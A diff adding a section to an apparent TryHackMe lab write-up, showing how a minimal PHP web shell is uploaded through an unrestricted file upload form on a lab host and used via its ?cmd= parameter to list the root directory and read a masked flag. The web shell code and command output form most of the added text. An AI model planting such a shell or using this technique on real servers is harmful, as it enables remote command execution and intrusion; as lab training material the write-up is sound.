@@ -80,6 +80,9 @@ pwd
 
 
 
+
+
+
 ## Task 8: Practical Task 
 
 #### Q: Using a reverse or bind shell, exploit the command injection vulnerability to get a shell. What is the content of the flag saved in the / directory?
@@ -178,6 +181,59 @@ cat flag.txt
 
 THM{0f2*************************************}
 ```
+<br />
+
+
+
+
+#### Q: Using a web shell, exploit the unrestricted file upload vulnerability and get a shell. What is the content of the flag saved in the / directory?
+A: THM{202*************************************} 
+
+Saved the shell.php file locally on the AttackBox machine. Then uploaded it via the form at http://10.65.145.46:8082/ using Firefox (from AttackBox machine).  
+```php
+<?php
+if (isset($_GET['cmd'])) {
+    system($_GET['cmd']);
+}
+?>
+```
+
+Navigated to ```http://10.65.145.46:8082/uploads/shell.php``` and took advantage of the ```?cmd=``` query string parameter:  
+```bash 
+http://10.65.145.46:8082/uploads/shell.php?cmd=whoami 
+www-data 
+
+http://10.65.145.46:8082/uploads/shell.php?cmd=ls%20-la%20/ 
+total 84
+drwxr-xr-x   1 root root 4096 Oct 18  2024 .
+drwxr-xr-x   1 root root 4096 Oct 18  2024 ..
+-rwxr-xr-x   1 root root    0 Oct 18  2024 .dockerenv
+drwxr-xr-x   1 root root 4096 Nov 15  2022 bin
+drwxr-xr-x   2 root root 4096 Sep  3  2022 boot
+drwxr-xr-x   5 root root  340 Dec 14 04:29 dev
+drwxr-xr-x   1 root root 4096 Oct 18  2024 etc
+-rw-r--r--   1 root root   46 Oct 18  2024 flag.txt
+drwxr-xr-x   2 root root 4096 Sep  3  2022 home
+drwxr-xr-x   1 root root 4096 Nov 15  2022 lib
+drwxr-xr-x   2 root root 4096 Nov 14  2022 lib64
+drwxr-xr-x   2 root root 4096 Nov 14  2022 media
+drwxr-xr-x   2 root root 4096 Nov 14  2022 mnt
+drwxr-xr-x   2 root root 4096 Nov 14  2022 opt
+dr-xr-xr-x 272 root root    0 Dec 14 04:29 proc
+drwx------   1 root root 4096 Nov 15  2022 root
+drwxr-xr-x   1 root root 4096 Nov 15  2022 run
+drwxr-xr-x   1 root root 4096 Nov 15  2022 sbin
+drwxr-xr-x   2 root root 4096 Nov 14  2022 srv
+dr-xr-xr-x  13 root root    0 Dec 14 04:29 sys
+drwxrwxrwt   1 root root 4096 Dec 14 06:13 tmp
+drwxr-xr-x   1 root root 4096 Nov 14  2022 usr
+drwxr-xr-x   1 root root 4096 Nov 15  2022 var
+
+
+http://10.65.145.46:8082/uploads/shell.php?cmd=cat%20/flag.txt
+THM{202*************************************} 
+```
+
 
 
 
